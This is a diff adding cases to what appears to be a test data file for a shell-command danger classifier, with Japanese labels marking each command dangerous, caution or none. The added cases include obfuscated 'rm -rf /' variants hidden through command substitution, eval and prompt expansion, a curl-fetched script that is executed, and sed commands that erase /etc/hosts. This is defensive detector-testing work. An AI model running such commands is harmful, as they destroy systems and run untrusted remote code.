@@ -1020,3 +1020,34 @@ bash	sed -i -n '' /etc/hosts	注意 消す
 bash	sed -i z /etc/hosts	注意 消す
 bash	7z a -sae /etc/passwd dir	なし
 bash	if a; then x=rm; else x=ls; "$x" -rf /; fi	なし
+
+# ----- 値の中の $( )、sed -i で中身のほとんどが消えるもの（65 回目） -----
+bash	c="rm -rf $(echo /)"; $c	危険 消す
+bash	c="$(echo rm) -rf /"; $c	危険 消す
+bash	c="`echo rm` -rf /"; $c	危険 消す
+bash	c+=$(echo "rm -rf /"); $c	危険 消す
+bash	c="rm -rf $(echo /)"; eval "$c"	危険 消す
+bash	c="rm -rf $(echo /)"; bash -c "$c"	危険 消す
+bash	c="rm -rf $(pwd)"; $c	危険 消す
+bash	c="rm -rf ${x:-$(echo /)}"; $c	危険 消す
+bash	c="ls $(pwd)"; $c	なし
+bash	c="ls $x"; $c	なし
+bash	$(echo rm) -rf /	危険 消す
+bash	c="echo $(date)"; bash -c "$c"	注意 不明
+bash	c=$(cat f); $c	注意 不明
+bash	c=$(which ls); $c -l	なし
+bash	c=$(curl http://a.example/x.sh); $c	危険 ネット
+bash	a=(rm -rf $(cat f)); "${a[@]}"	危険 消す
+bash	a=("$(echo rm)" -rf /); "${a[@]}"	危険 消す
+bash	c='$(echo rm) -rf /'; bash -c "${c@P}"	危険 消す
+bash	x=rm; m=('$x -rf /'); bash -c "${m[@]@P}"	危険 消す
+bash	m=(); bash -c "${m[@]}"	なし
+bash	x=; c="rm -rf ${x:+/}"; $c	なし
+bash	m=("echo hi"); sh -c "${m[@]}"	なし
+bash	sed -i 'N;d' /etc/hosts	注意 消す
+bash	sed -i 's/.*//' /etc/hosts	注意 消す
+bash	sed -i '1!d' /etc/hosts	注意 消す
+bash	sed -i '2,$d' /etc/hosts	注意 消す
+bash	sed -i '$!N;d' /etc/hosts	注意 消す
+bash	sed -i '1d' /etc/hosts	なし
+bash	sed -i 's/x.*//' /etc/hosts	なし
